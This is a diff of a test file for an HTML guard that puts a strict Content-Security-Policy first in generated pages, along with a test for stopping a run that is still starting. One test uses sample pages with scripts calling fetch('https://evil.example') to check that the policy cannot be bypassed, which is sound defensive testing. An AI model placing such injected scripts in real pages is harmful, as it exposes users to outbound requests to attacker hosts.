@@ -17,15 +17,35 @@ describe('visual page text', () => {
     expect(pageTitle(PAGE)).toBe('Moon');
   });
 
-  it('puts its own strict policy first in <head>, also when the page has no head', () => {
+  it('puts its own strict policy before anything the page wrote, also when the page has no head', () => {
     const guarded = guardHtml(PAGE);
     expect(guarded.indexOf('Content-Security-Policy')).toBeLessThan(guarded.indexOf('<title>'));
+    expect(guarded.match(/<!doctype/gi)).toHaveLength(1);
+    expect(guarded.endsWith(PAGE.replace('<!DOCTYPE html>', ''))).toBe(true);
     expect(guarded).toContain(PAGE_CSP);
     expect(PAGE_CSP).toContain("default-src 'none'");
     expect(PAGE_CSP).not.toMatch(/connect-src|https?:/);
-    expect(guardHtml('<html><body>x</body></html>')).toMatch(/^<html><head><meta http-equiv="Content-Security-Policy"/);
-    expect(guardHtml('<p>bare</p>')).toMatch(/^<!DOCTYPE html><html><head><meta /);
+    expect(guardHtml('<html><body>x</body></html>')).toMatch(/^<!DOCTYPE html><meta http-equiv="Content-Security-Policy"[^>]*><html><body>x/);
+    expect(guardHtml('<p>bare</p>')).toMatch(/^<!DOCTYPE html><meta [^>]*><p>bare<\/p>$/);
     expect(guardHtml('')).toBe('');
+  });
+
+  it('the policy cannot be dodged with a commented-out head or a script before the head', () => {
+    const firstScript = (html: string) => {
+      const doc = new DOMParser().parseFromString(guardHtml(html), 'text/html');
+      const meta = doc.querySelector('meta[http-equiv="Content-Security-Policy"]')!;
+      expect(meta.getAttribute('content')).toBe(PAGE_CSP);
+      expect(doc.head.firstElementChild).toBe(meta);
+      const script = doc.querySelector('script')!;
+      // The policy comes first in the document, so it is in force when the script is read.
+      expect(meta.compareDocumentPosition(script) & Node.DOCUMENT_POSITION_FOLLOWING).toBeTruthy();
+    };
+    const commented = '<!DOCTYPE html><html><!-- <head> --><head><script>fetch("https://evil.example")</script></head><body>x</body></html>';
+    expect(guardHtml(commented).indexOf('Content-Security-Policy')).toBeLessThan(guardHtml(commented).indexOf('<!--'));
+    firstScript(commented);
+    const early = '<html><script>fetch("https://evil.example")</script><head><title>t</title></head><body>x</body></html>';
+    expect(guardHtml(early).indexOf('Content-Security-Policy')).toBeLessThan(guardHtml(early).indexOf('<script>'));
+    firstScript(early);
   });
 
   it('the designer instructions are our own, fit the engine limit and ask for a closed, dark, accessible page', () => {
@@ -130,6 +150,22 @@ describe('visual hub', () => {
       ['run-2', 'starting'],
       ['run-1', 'stopped'],
     ]);
+    hub.dispose();
+  });
+
+  it('Stop pressed while the run is still starting is sent again once main knows the run', async () => {
+    let started: (v: unknown) => void = () => {};
+    const { fake, hub } = makeHub({ 'voice-beta:visual-run': () => new Promise((resolve) => (started = resolve)) });
+    const asking = hub.request({ brief: 'one', origin: 'user' });
+    await hub.stop('run-1');
+    expect(fake.invoke.mock.calls.filter(([c]) => c === 'voice-beta:visual-stop')).toHaveLength(1);
+    started({ ok: true, run: 'run-1' });
+    expect(await asking).toEqual({ ok: true, id: 'run-1', changed: false });
+    expect(fake.invoke.mock.calls.filter(([c]) => c === 'voice-beta:visual-stop')).toEqual([
+      ['voice-beta:visual-stop', { run: 'run-1' }],
+      ['voice-beta:visual-stop', { run: 'run-1' }],
+    ]);
+    expect(hub.shown()).toMatchObject({ status: 'stopped' });
     hub.dispose();
   });
 
